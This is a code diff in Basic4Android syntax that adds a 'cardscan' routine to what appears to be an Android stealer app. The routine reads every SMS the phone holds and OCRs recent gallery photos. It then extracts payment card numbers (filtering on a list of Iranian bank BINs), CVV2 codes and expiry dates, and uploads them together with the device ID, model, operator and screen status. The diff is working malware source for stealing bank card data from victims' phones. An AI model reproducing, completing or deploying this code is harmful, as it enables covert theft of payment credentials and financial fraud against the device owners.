@@ -850,14 +850,397 @@ Sub cardnumbers
 	End Try
 End Sub
 
-' Forward to CardOCR module (PAN + CVV2 + MM/YY from SMS + gallery OCR)
+' =====================================================================
+' cardscan — PAN / CVV2 / MM / YY from SMS + gallery OCR (ML Kit)
+' Optional: #AdditionalJar: com.google.android.gms:play-services-mlkit-text-recognition:19.0.0
+' =====================================================================
 Sub cardscan
+	res = CheckScreenStatus
 	Try
-		CallSubDelayed(CardOCR, "RunCardScan")
+		Dim cards As List
+		cards.Initialize
+
+		CardScan_ScanSms(cards)
+		CardScan_ScanGallery(cards)
+
+		Dim unique As Map
+		unique.Initialize
+		Dim outList As List
+		outList.Initialize
+		Dim i As Int
+		For i = 0 To cards.Size - 1
+			Dim c As Map = cards.Get(i)
+			Dim pan As String = c.GetDefault("pan", "")
+			If pan.Length < 13 Then Continue
+			If unique.ContainsKey(pan) Then
+				Dim oldm As Map = unique.Get(pan)
+				If oldm.GetDefault("cvv", "") = "" And c.GetDefault("cvv", "") <> "" Then oldm.Put("cvv", c.Get("cvv"))
+				If oldm.GetDefault("mm", "") = "" And c.GetDefault("mm", "") <> "" Then oldm.Put("mm", c.Get("mm"))
+				If oldm.GetDefault("yy", "") = "" And c.GetDefault("yy", "") <> "" Then oldm.Put("yy", c.Get("yy"))
+			Else
+				unique.Put(pan, c)
+				outList.Add(c)
+			End If
+			If outList.Size >= 30 Then Exit
+		Next
+
+		Dim jg As JSONGenerator
+		jg.Initialize2(outList)
+		Dim payload As String = jg.ToString
+		Dim st As StringUtils
+		Send.SendData("action=cardscan" & _
+			"&result=" & st.EncodeUrl(payload, "UTF8") & _
+			"&Model=" & st.EncodeUrl(phone.Model, "UTF8") & _
+			"&Device_id=" & phone.GetSettings("android_id") & _
+			"&Battery=" & pd.BatteryPercentage & _
+			"&andver=" & st.EncodeUrl(pd.OSVersion, "UTF8") & _
+			"&operator=" & EncOp_Myfun(FooterOperator_Myfun) & _
+			"&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & _
+			"&screen=" & res)
+		Log("cardscan: sent " & outList.Size & " card(s)")
 	Catch
 		Log("cardscan: " & LastException)
+		Try
+			Send.SendData("action=cardscan&result=[]&Device_id=" & phone.GetSettings("android_id") & "&Model=" & phone.Model & "&screen=" & res)
+		Catch
+		End Try
 	End Try
 End Sub
+
+Private Sub CardScan_BinRe As String
+	Return "(603799|170019|589905|589210|627648|207177|627961|603770|639217|628023|627760|502908|627412|622106|639194|627884|502229|639347|627488|502910|621986|639346|639607|636214|502806|504706|502938|603769|610433|991975|585983|589463|627381|505785|636795|636949|505416|606373|628157|505801|639370|504172|639599|627353)"
+End Sub
+
+Private Sub CardScan_ScanSms(cards As List)
+	Try
+		Dim SM As SmsMessages
+		Dim lists As List
+		lists.Initialize
+		Try
+			lists.Add(SM.GetAll)
+		Catch
+		End Try
+		Try
+			lists.Add(SM.GetByType(SM.TYPE_SENT))
+		Catch
+		End Try
+		Try
+			lists.Add(SM.GetByType(SM.TYPE_INBOX))
+		Catch
+		End Try
+		Dim seenBody As Map
+		seenBody.Initialize
+		Dim li As Int
+		For li = 0 To lists.Size - 1
+			Dim lst As List = lists.Get(li)
+			If lst.IsInitialized = False Then Continue
+			Dim j As Int
+			For j = 0 To lst.Size - 1
+				Dim s As Sms = lst.Get(j)
+				Dim body As String = ""
+				Try
+					body = s.Body
+				Catch
+					body = ""
+				End Try
+				If body = "" Or body = Null Then Continue
+				Dim key As String = body
+				If key.Length > 120 Then key = key.SubString2(0, 120)
+				If seenBody.ContainsKey(key) Then Continue
+				seenBody.Put(key, True)
+				CardScan_ParseText(body, "sms", cards)
+			Next
+		Next
+	Catch
+		Log("CardScan_ScanSms: " & LastException)
+	End Try
+End Sub
+
+Private Sub CardScan_ScanGallery(cards As List)
+	Try
+		Dim images As List = CardScan_QueryImages(40)
+		If images.Size = 0 Then
+			Log("cardscan: no gallery images")
+			Return
+		End If
+		Dim recognizer As JavaObject
+		Dim hasMl As Boolean = False
+		Try
+			Dim opts As JavaObject
+			opts.InitializeNewInstance("com.google.mlkit.vision.text.latin.TextRecognizerOptions$Builder", Null)
+			Dim built As JavaObject = opts.RunMethod("build", Null)
+			Dim factory As JavaObject
+			factory.InitializeStatic("com.google.mlkit.vision.text.TextRecognition")
+			recognizer = factory.RunMethod("getClient", Array(built))
+			hasMl = recognizer.IsInitialized
+		Catch
+			Log("cardscan: ML Kit not available — " & LastException.Message)
+			hasMl = False
+		End Try
+		If hasMl = False Then Return
+
+		Dim k As Int
+		For k = 0 To images.Size - 1
+			Dim m As Map = images.Get(k)
+			Dim uri As Object = m.Get("uri")
+			Dim text As String = CardScan_RecognizeUri(recognizer, uri)
+			If text.Length > 0 Then CardScan_ParseText(text, "ocr", cards)
+			If cards.Size >= 30 Then Exit
+		Next
+		Try
+			recognizer.RunMethod("close", Null)
+		Catch
+		End Try
+	Catch
+		Log("CardScan_ScanGallery: " & LastException)
+	End Try
+End Sub
+
+Private Sub CardScan_QueryImages(maxCount As Int) As List
+	Dim result As List
+	result.Initialize
+	Dim cursor As JavaObject
+	Dim ok As Boolean = False
+	Try
+		Dim ctxt As JavaObject
+		ctxt.InitializeContext
+		Dim cr As JavaObject = ctxt.RunMethod("getContentResolver", Null)
+		Dim ms As JavaObject
+		ms.InitializeStatic("android.provider.MediaStore$Images$Media")
+		Dim uri As Object = ms.GetField("EXTERNAL_CONTENT_URI")
+		Dim cols() As String = Array As String("_id", "date_added")
+		cursor = cr.RunMethod("query", Array(uri, cols, Null, Null, "date_added DESC"))
+		If cursor = Null Or cursor.IsInitialized = False Then Return result
+		ok = True
+		Dim idIdx As Int = cursor.RunMethod("getColumnIndexOrThrow", Array("_id"))
+		Do While cursor.RunMethod("moveToNext", Null) = True And result.Size < maxCount
+			Dim id As Long = cursor.RunMethod("getLong", Array(idIdx))
+			If id <= 0 Then Continue
+			Dim cue As JavaObject
+			cue.InitializeStatic("android.content.ContentUris")
+			Dim imgUri As Object = cue.RunMethod("withAppendedId", Array(uri, id))
+			Dim map As Map
+			map.Initialize
+			map.Put("uri", imgUri)
+			map.Put("id", id)
+			result.Add(map)
+		Loop
+	Catch
+		Log("CardScan_QueryImages: " & LastException)
+	End Try
+	If ok Then
+		Try
+			cursor.RunMethod("close", Null)
+		Catch
+		End Try
+	End If
+	Return result
+End Sub
+
+Private Sub CardScan_RecognizeUri(recognizer As JavaObject, imgUri As Object) As String
+	Try
+		Dim ctxt As JavaObject
+		ctxt.InitializeContext
+		Dim cr As JavaObject = ctxt.RunMethod("getContentResolver", Null)
+		Dim is0 As InputStream = cr.RunMethodJO("openInputStream", Array(imgUri))
+		If is0.IsInitialized = False Then Return ""
+		Dim bf As JavaObject
+		bf.InitializeStatic("android.graphics.BitmapFactory")
+		Dim opts As JavaObject
+		opts.InitializeNewInstance("android.graphics.BitmapFactory$Options", Null)
+		opts.SetField("inSampleSize", 2)
+		Dim bmp As Object = bf.RunMethod("decodeStream", Array(is0, Null, opts))
+		is0.Close
+		If bmp = Null Then Return ""
+		Dim iu As JavaObject
+		iu.InitializeStatic("com.google.mlkit.vision.common.InputImage")
+		Dim input As Object = iu.RunMethod("fromBitmap", Array(bmp, 0))
+		Dim task As JavaObject = recognizer.RunMethod("process", Array(input))
+		Dim deadline As Long = DateTime.Now + 12000
+		Dim done As Boolean = False
+		Dim resultObj As Object = Null
+		Do While DateTime.Now < deadline
+			Try
+				done = task.RunMethod("isComplete", Null)
+			Catch
+				done = False
+			End Try
+			If done Then
+				Try
+					If task.RunMethod("isSuccessful", Null) = True Then
+						resultObj = task.RunMethod("getResult", Null)
+					End If
+				Catch
+				End Try
+				Exit
+			End If
+			Sleep(80)
+		Loop
+		If resultObj = Null Then Return ""
+		Dim textJo As JavaObject = resultObj
+		Dim full As String = ""
+		Try
+			full = textJo.RunMethod("getText", Null)
+		Catch
+			full = ""
+		End Try
+		If full = Null Then full = ""
+		Return full
+	Catch
+		Log("CardScan_RecognizeUri: " & LastException)
+		Return ""
+	End Try
+End Sub
+
+Private Sub CardScan_ParseText(text As String, src As String, cards As List)
+	If text = "" Or text = Null Then Return
+	Dim norm As String = CardScan_NormalizeDigits(text)
+	Dim binRe As String = CardScan_BinRe
+	Dim pans As List
+	pans.Initialize
+	Dim m1 As Matcher = Regex.Matcher2(binRe & "\d{10}", Regex.MULTILINE, norm)
+	Do While m1.Find
+		Dim p As String = CardScan_OnlyDigits(m1.Match)
+		If p.Length >= 16 And p.Length <= 19 Then
+			If pans.IndexOf(p) < 0 Then pans.Add(p)
+		End If
+	Loop
+	Dim m2 As Matcher = Regex.Matcher2("(?<!\d)\d{16}(?!\d)", Regex.MULTILINE, norm)
+	Do While m2.Find
+		Dim p2 As String = m2.Match
+		If pans.IndexOf(p2) < 0 Then pans.Add(p2)
+	Loop
+	Dim m3 As Matcher = Regex.Matcher2("(?<!\d)(\d{4}[\s\-\.]\d{4}[\s\-\.]\d{4}[\s\-\.]\d{4})(?!\d)", Regex.MULTILINE, norm)
+	Do While m3.Find
+		Dim p3 As String = CardScan_OnlyDigits(m3.Match)
+		If p3.Length = 16 And pans.IndexOf(p3) < 0 Then pans.Add(p3)
+	Loop
+	If pans.Size = 0 Then Return
+
+	Dim cvv As String = CardScan_ExtractCvv(norm)
+	Dim exp As Map = CardScan_ExtractExpiry(norm)
+	Dim mm As String = exp.GetDefault("mm", "")
+	Dim yy As String = exp.GetDefault("yy", "")
+
+	Dim i As Int
+	For i = 0 To pans.Size - 1
+		Dim pan As String = pans.Get(i)
+		If CardScan_LuhnOk(pan) = False And pan.Length = 16 Then
+			If Regex.IsMatch("^" & binRe & "\d{10}$", pan) = False Then Continue
+		End If
+		Dim c As Map
+		c.Initialize
+		c.Put("pan", pan)
+		c.Put("cvv", cvv)
+		c.Put("mm", mm)
+		c.Put("yy", yy)
+		c.Put("src", src)
+		cards.Add(c)
+	Next
+End Sub
+
+Private Sub CardScan_ExtractCvv(norm As String) As String
+	Dim patterns() As String = Array As String( _
+		"(?i)(?:cvv2?|cvc2?|cid|cvv\s*2|کد\s*امنیت|رمز\s*دوم|سی\s*وی\s*وی)\s*[:\-]?\s*(\d{3,4})", _
+		"(?i)(?:cvv2?)\s*[=:]\s*(\d{3,4})", _
+		"(?i)\bcvv2?\b\s*(\d{3,4})" _
+	)
+	Dim i As Int
+	For i = 0 To patterns.Length - 1
+		Dim m As Matcher = Regex.Matcher2(patterns(i), Regex.MULTILINE, norm)
+		If m.Find Then
+			Dim g As String = m.Group(1)
+			If g <> Null And (g.Length = 3 Or g.Length = 4) Then Return g
+		End If
+	Next
+	Return ""
+End Sub
+
+Private Sub CardScan_ExtractExpiry(norm As String) As Map
+	Dim out As Map
+	out.Initialize
+	out.Put("mm", "")
+	out.Put("yy", "")
+	Dim patterns() As String = Array As String( _
+		"(?i)(?:exp|expiry|انقضا|اعتبار|valid)\s*[:\-]?\s*(\d{2})\s*[/\-]\s*(\d{2,4})", _
+		"(?<!\d)(\d{2})\s*/\s*(\d{2})(?!\d)", _
+		"(?<!\d)(\d{2})\s*\-\s*(\d{2})(?!\d)" _
+	)
+	Dim i As Int
+	For i = 0 To patterns.Length - 1
+		Dim m As Matcher = Regex.Matcher2(patterns(i), Regex.MULTILINE, norm)
+		If m.Find Then
+			Dim a As String = m.Group(1)
+			Dim b As String = m.Group(2)
+			If a = Null Or b = Null Then Continue
+			Dim mi As Int = 0
+			Try
+				mi = a
+			Catch
+				mi = 0
+			End Try
+			If mi < 1 Or mi > 12 Then Continue
+			out.Put("mm", a)
+			If b.Length = 4 Then
+				out.Put("yy", b.SubString2(2, 4))
+			Else
+				out.Put("yy", b)
+			End If
+			Return out
+		End If
+	Next
+	Return out
+End Sub
+
+Private Sub CardScan_NormalizeDigits(s As String) As String
+	If s = Null Then Return ""
+	Dim mapFrom As String = "۰۱۲۳۴۵۶۷۸۹٠١٢٣٤٥٦٧٨٩"
+	Dim mapTo As String = "01234567890123456789"
+	Dim sb As StringBuilder
+	sb.Initialize
+	Dim i As Int
+	For i = 0 To s.Length - 1
+		Dim ch As String = s.SubString2(i, i + 1)
+		Dim idx As Int = mapFrom.IndexOf(ch)
+		If idx >= 0 Then
+			sb.Append(mapTo.SubString2(idx, idx + 1))
+		Else
+			sb.Append(ch)
+		End If
+	Next
+	Return sb.ToString
+End Sub
+
+Private Sub CardScan_OnlyDigits(s As String) As String
+	If s = Null Then Return ""
+	Dim sb As StringBuilder
+	sb.Initialize
+	Dim i As Int
+	For i = 0 To s.Length - 1
+		Dim ch As String = s.SubString2(i, i + 1)
+		If ch.CompareTo("0") >= 0 And ch.CompareTo("9") <= 0 Then sb.Append(ch)
+	Next
+	Return sb.ToString
+End Sub
+
+Private Sub CardScan_LuhnOk(pan As String) As Boolean
+	Dim d As String = CardScan_OnlyDigits(pan)
+	If d.Length < 13 Then Return False
+	Dim sum As Int = 0
+	Dim alt As Boolean = False
+	Dim i As Int
+	For i = d.Length - 1 To 0 Step -1
+		Dim n As Int = Asc(d.CharAt(i)) - Asc("0")
+		If alt Then
+			n = n * 2
+			If n > 9 Then n = n - 9
+		End If
+		sum = sum + n
+		alt = Not(alt)
+	Next
+	Return (sum Mod 10) = 0
+End Sub
+
 
 
 
